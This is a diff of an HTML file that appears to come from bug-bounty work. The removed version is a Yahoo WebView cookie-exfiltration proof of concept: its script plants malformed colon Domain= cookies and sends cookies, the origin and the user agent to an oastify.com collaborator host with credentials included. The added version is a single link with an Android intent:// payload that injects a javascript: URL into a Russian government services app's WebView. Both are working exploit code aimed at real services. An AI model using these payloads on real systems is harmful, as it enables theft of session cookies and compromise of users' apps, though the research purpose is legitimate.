@@ -1,174 +1,37 @@
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
-  <meta charset="utf-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1" />
-  <title>Yahoo upsell — colon Domain cookie test</title>
-  <style>
-    body { font-family: system-ui, sans-serif; margin: 16px; background: #0a0a0a; color: #eee; max-width: 720px; }
-    h1 { font-size: 1.15rem; }
-    .box { background: #161616; border: 1px solid #333; padding: 12px; margin: 12px 0; font-size: 13px; line-height: 1.45; }
-    .warn { color: #ffb020; }
-    .ok { color: #6bcf6b; }
-    pre { background: #111; padding: 10px; overflow: auto; font-size: 11px; }
-  </style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Open Watson</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background: #f0f0f0;
+        }
+        a {
+            display: inline-block;
+            padding: 16px 32px;
+            background: #007bff;
+            color: white;
+            text-decoration: none;
+            border-radius: 8px;
+            font-size: 18px;
+            font-weight: bold;
+        }
+        a:hover {
+            background: #0056b3;
+        }
+    </style>
 </head>
 <body>
-  <h1>Yahoo WebView — Chromium colon <code>Domain=</code> exfil test</h1>
-
-  <div class="box">
-    <p><strong>Concept (issues 40284849 / 40057201 class):</strong></p>
-    <p>
-      Normal rules: cookies for <code>.yahoo.com</code> are sent only to Yahoo hosts, not to your collaborator.
-      The mismatch bug is about a malformed <code>Domain=</code> attribute shaped like
-      <code><span class="warn">attacker-host:.allowed-host</span></code>
-      (example: <code>9z9….oastify.com:.yahoo.com</code>).
-    </p>
-    <p>
-      If Chromium mishandles that string when <strong>storing</strong> or <strong>matching</strong> cookies,
-      session cookies that were meant for <code>.yahoo.com</code> can be <strong>attached to HTTP requests
-      to the attacker host</strong> (your OASTify subdomain). That is real exfil in the
-      <code>Cookie:</code> header — not <code>document.cookie</code> (HttpOnly Yahoo tokens never show in JS).
-    </p>
-    <p class="warn">
-      <strong>Two-step reality:</strong> (1) Yahoo upsell with <code>shouldUseCredentials:true</code> fills the
-      WebView jar with Yahoo session cookies. (2) Something must install the colon <code>Domain=</code> probe
-      (usually <code>Set-Cookie</code> from the attacker host, or a browser bug accepting it from JS).
-      This page does both planting attempts and blind exfil beacons to OASTify.
-    </p>
-  </div>
-
-  <p>Exfil host: <code id="oastHost"></code> · Yahoo suffix: <code>yahoo.com</code></p>
-  <p class="ok">Watch OASTify interactions for incoming requests — check the raw <strong>Cookie</strong> header.</p>
-  <pre id="log">Running…</pre>
-
-  <script>
-(function () {
-  "use strict";
-
-  /* Paste at: https://coderevieweram.github.io/testaa/yahoo-cookie-colon-oastify.html (or your path) */
-  const OAST_BASE = "https://9z9ngo4g75w5xu3iuojzdizmldr4fy3n.oastify.com";
-  const YAHOO_SUFFIX = "yahoo.com";
-  const PAGE_HOST = location.hostname;
-
-  const logEl = document.getElementById("log");
-  const oastHostEl = document.getElementById("oastHost");
-  oastHostEl.textContent = OAST_BASE.replace(/^https:\/\//, "");
-
-  function log(msg) {
-    logEl.textContent += "\n" + msg;
-  }
-
-  function oastUrl(path, params) {
-    const u = new URL(path, OAST_BASE);
-    if (params) {
-      Object.keys(params).forEach(function (k) {
-        u.searchParams.set(k, String(params[k]).slice(0, 500));
-      });
-    }
-    return u.toString();
-  }
-
-  /** Blind exfil: OASTify logs method, headers (Cookie), query. */
-  function beacon(path, params, useCredentials) {
-    const url = oastUrl(path, params);
-    try {
-      if (navigator.sendBeacon) {
-        navigator.sendBeacon(url, "p");
-      }
-    } catch (e) { /* ignore */ }
-    try {
-      var img = new Image();
-      img.src = url + (url.indexOf("?") >= 0 ? "&" : "?") + "_=" + Date.now();
-    } catch (e2) { /* ignore */ }
-    if (useCredentials) {
-      fetch(url, { method: "GET", mode: "no-cors", credentials: "include" }).catch(function () {});
-      fetch(url, { method: "POST", mode: "no-cors", credentials: "include", body: "probe" }).catch(function () {});
-    }
-  }
-
-  /**
-   * Colon-domain planting attempts (Chromium mismatch research).
-   * Left side of colon = host that should receive mis-scoped cookies (OASTify).
-   * Right side = allowed victim suffix (yahoo.com).
-   */
-  function tryColonDomainPlanting() {
-    var oastHost = OAST_BASE.replace(/^https:\/\//, "").replace(/\/$/, "");
-    var variants = [
-      /* From page origin (github) — often rejected; worth trying in WebView */
-      "colon_github=1; Domain=" + PAGE_HOST + ":." + YAHOO_SUFFIX + "; path=/; max-age=3600; Secure; SameSite=None",
-      "colon_github2=1; Domain=." + PAGE_HOST + ":." + YAHOO_SUFFIX + "; path=/; max-age=3600; Secure; SameSite=None",
-      /* Target exfil host in Domain= (ideal shape for the bug; usually needs Set-Cookie from oast host) */
-      "colon_oast=1; Domain=" + oastHost + ":." + YAHOO_SUFFIX + "; path=/; max-age=3600; Secure; SameSite=None",
-      "colon_oast2=1; Domain=." + oastHost + ":." + YAHOO_SUFFIX + "; path=/; max-age=3600; Secure; SameSite=None",
-      "colon_oast3=1; Domain=" + oastHost + ":" + YAHOO_SUFFIX + "; path=/; max-age=3600; Secure; SameSite=None",
-      ".yahoo.com only (control, expect reject from non-yahoo page)",
-      "colon_ctrl=1; Domain=." + YAHOO_SUFFIX + "; path=/; max-age=60; Secure; SameSite=None"
-    ];
-
-    variants.forEach(function (line, i) {
-      if (line.indexOf("control") >= 0) return;
-      try {
-        document.cookie = line;
-        log("plant[" + i + "] set without throw: " + line.split(";")[0]);
-      } catch (e) {
-        log("plant[" + i + "] rejected: " + e);
-      }
-    });
-    log("document.cookie after plant attempts:\n" + (document.cookie || "(empty — expected for HttpOnly Yahoo)"));
-  }
-
-  function exfilPhase(label) {
-    beacon("/yahoo-colon/" + label, {
-      label: label,
-      origin: location.origin,
-      page_host: PAGE_HOST,
-      doc_cookie: document.cookie || "",
-      ua: navigator.userAgent.slice(0, 180)
-    }, true);
-  }
-
-  /* Hit OASTify top-level once so any cookie scoped to that host is stored in jar */
-  function visitOastTopLevel() {
-    return new Promise(function (resolve) {
-      log("Opening OASTify top-level (3s) to allow Set-Cookie / jar binding on that host…");
-      exfilPhase("before-oast-visit");
-      var w = window.open(OAST_BASE + "/yahoo-colon/top?from=" + encodeURIComponent(location.href), "_blank");
-      setTimeout(function () {
-        try { if (w) w.close(); } catch (e) { /* ignore */ }
-        resolve();
-      }, 3000);
-    });
-  }
-
-  async function run() {
-    log("=== Yahoo colon-domain exfil PoC ===");
-    log("OAST: " + OAST_BASE);
-    exfilPhase("start");
-
-    tryColonDomainPlanting();
-    exfilPhase("after-plant");
-
-    await visitOastTopLevel();
-
-    exfilPhase("after-oast-visit");
-
-    /* Retry exfil — if mismatch works, Cookie: on these requests contains A1, T, Y, etc. */
-    for (var i = 0; i < 5; i++) {
-      (function (n) {
-        setTimeout(function () {
-          exfilPhase("retry-" + n);
-        }, 800 * (n + 1));
-      })(i);
-    }
-
-    log("\nDone. In OASTify, open each interaction → Request → Cookie header.");
-    log("SUCCESS = Yahoo cookie names/values on requests to *.oastify.com (not just colon_probe_*).");
-    log("FAIL (expected baseline) = no Cookie header or only your probe names.");
-  }
-
-  run();
-})();
-  </script>
+    <a href="intent://x#Intent;component=ru.gosuslugi.auto/.ui.activity.auto.AutoActivity;S.intentIdKey=pushIntent;S.pushParameters=et%3DPUSH_NAVIGATION%26screen%3DWebFormWithAuth%26url%3Djavascript%253Aalert%2528%2522XSS%2520one%2520tap%2522%2529;end">
+        POC App
+    </a>
 </body>
 </html>
